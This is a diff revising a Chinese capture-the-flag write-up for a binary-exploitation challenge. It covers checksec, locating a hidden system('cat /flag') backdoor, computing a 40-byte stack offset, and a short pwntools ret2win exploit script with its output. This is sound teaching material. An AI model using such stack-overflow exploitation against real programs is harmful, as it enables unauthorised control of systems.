@@ -1,10 +1,8 @@
 # badge 题解
 
-这题是六题里最白给的，别想复杂了。
+这题是六题里最白给的，别想复杂。
 
-## 拿到附件
-
-照例 `file` + `checksec` 一条龙：
+拿到附件，`file` 和 `checksec` 走一遍：
 
 ```
 $ file badge
@@ -19,9 +17,9 @@ $ checksec --file=badge
     PIE:        No PIE (0x400000)
 ```
 
-No PIE、没 canary、NX 开着。没 PIE 说明代码段的地址是死的，没 canary 说明栈可以随便写穿——这俩凑一块，基本就是明示让你溢栈了。
+No PIE、没 canary、NX 开着。没 PIE 意味着代码段地址是死的，没 canary 意味着栈能随便写穿，两个凑一起基本就是明示让你溢栈。
 
-先正常玩一下：
+正常玩一下：
 
 ```
 访客登记系统 v0.3
@@ -35,49 +33,47 @@ No PIE、没 canary、NX 开着。没 PIE 说明代码段的地址是死的，�
 打印完成。
 ```
 
+就是个打印访客证的小程序，输入什么打印什么，看着挺正常。
+
 ![checksec](images/01-checksec.png)
 
 *图 1：checksec 和正常交互*
 
-就是个打印访客证的小程序，输入啥打印啥，看着挺正常。
-
-## 找后门
-
-`strings` 里直接有答案：
+真正露馅的是 `strings`：
 
 ```
 $ strings -tx badge | grep 'cat /flag'
    2008 cat /flag
 ```
 
-好家伙，`cat /flag` 直接写脸上了。
-
-附件是 strip 的，函数名一个没有，拿 `0x2008` 去代码段里找引用它的地方：
+`cat /flag` 直接写在字符串表里。附件 strip 过，函数名没了，但可以拿 `0x2008` 去代码段找谁引用它：
 
 ![backdoor](images/02-backdoor.png)
 
 *图 2：顺着 cat /flag 的地址反查*
 
-Ghidra 里这个函数长这样：
+Ghidra 里那个函数就是一句 `system("cat /flag")`，后面跟一个 `exit(0)`：
 
 ![backdoor-ghidra](images/02b-backdoor-ghidra.png)
 
-*图 3：`FUN_00401176`，就是 `system("cat /flag")` 加一个 `exit(0)`*
+*图 3：`FUN_00401176`*
 
-那还等啥，直接跳过去。
-
-## 偏移
-
-`main` 里关键就这几行：
+那就直接跳过去。`main` 里关键就这几行：
 
 ```asm
-4011de:	sub    $0x20,%rsp
-401205:	lea    -0x20(%rbp),%rax
-401209:	mov    $0x100,%edx
-401216:	call   401060 <read@plt>
+pwndbg> disassemble 0x4011da,0x401240
+   0x00000000004011da:	push   rbp
+   0x00000000004011db:	mov    rbp,rsp
+   0x00000000004011de:	sub    rsp,0x20
+   ...
+   0x0000000000401223:	lea    rax,[rbp-0x20]
+   0x0000000000401227:	mov    edx,0x100
+   0x000000000040122c:	mov    rsi,rax
+   0x000000000040122f:	mov    edi,0x0
+   0x0000000000401234:	call   0x401060 <read@plt>
 ```
 
-`buf` 在 `rbp-0x20`，`read` 却给了 `0x100` 字节。中间隔着 8 字节 saved rbp，所以返回地址在 `0x20 + 8 = 40`。
+`buf` 在 `rbp-0x20`，`read` 却给了 `0x100` 字节；中间隔着 8 字节 saved rbp，所以返回地址在 `0x20 + 8 = 40`。
 
 我不爱手算，直接 cyclic 对一下：
 
@@ -90,7 +86,7 @@ $ pwn cyclic -l 0x6161616c6161616b
 
 *图 4：偏移 40*
 
-## exp
+exp 就这么点东西：
 
 ```python
 #!/usr/bin/env python3
@@ -108,9 +104,9 @@ p.recvuntil('请输入访客姓名：'.encode())
 p.sendline(b'A' * OFFSET + p64(BACKDOOR))
 
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
-
 ```
-## 跑一下
+
+跑一下：
 
 ```
 $ python3 solve.py
@@ -125,4 +121,4 @@ flag{local_test_flag}
 
 *图 5：拿到 flag*
 
-那行「警告」是程序自己发现名字太长打的，跟利用没关系——`backdoor` 里 `cat` 完就 `exit` 了。
+那行「警告」是程序自己发现名字太长打的，和利用没关系——跳到 backdoor 之后 `cat` 完就 `exit` 了。
